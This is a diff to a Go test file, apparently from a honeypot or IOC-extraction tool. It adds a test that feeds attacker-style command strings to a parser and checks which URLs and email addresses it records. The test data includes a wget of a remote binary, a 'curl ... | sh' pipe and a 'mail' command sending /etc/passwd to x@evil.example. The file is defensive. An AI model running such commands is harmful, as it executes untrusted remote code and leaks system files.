@@ -1,6 +1,7 @@
 package main
 
 import (
+	"slices"
 	"strings"
 	"testing"
 )
@@ -74,6 +75,25 @@ func TestIOCFamilyKeyShared(t *testing.T) {
 	}
 	if !a || !b {
 		t.Fatal("the same planted key should give the same family key")
+	}
+}
+
+func TestIOCURLsAndEmails(t *testing.T) {
+	p := &Profile{Tags: map[string]bool{}}
+	p.trackCmd(`wget -t 1 http://94.102.61.22/b/amd64; curl -s http://188.34.190.1/x.sh | sh; mail x@evil.example < /etc/passwd; ping 8.8.8.8`)
+	got := strings.Join(p.URLs, " ")
+	if !strings.Contains(got, "http://94.102.61.22/b/amd64") || !strings.Contains(got, "http://188.34.190.1/x.sh") {
+		t.Fatalf("full URLs are IOCs, got %v", p.URLs)
+	}
+	if !slices.Contains(p.Emails, "x@evil.example") {
+		t.Fatalf("contact emails are IOCs, got %v", p.Emails)
+	}
+	// private and loopback URLs are ours, not the attacker's
+	p.trackCmd(`curl http://127.0.0.1:11434/api; curl http://10.20.6.8/x`)
+	for _, u := range p.URLs {
+		if strings.Contains(u, "127.0.0.1") || strings.Contains(u, "10.20.") {
+			t.Fatalf("internal URLs are not IOCs: %v", p.URLs)
+		}
 	}
 }
 
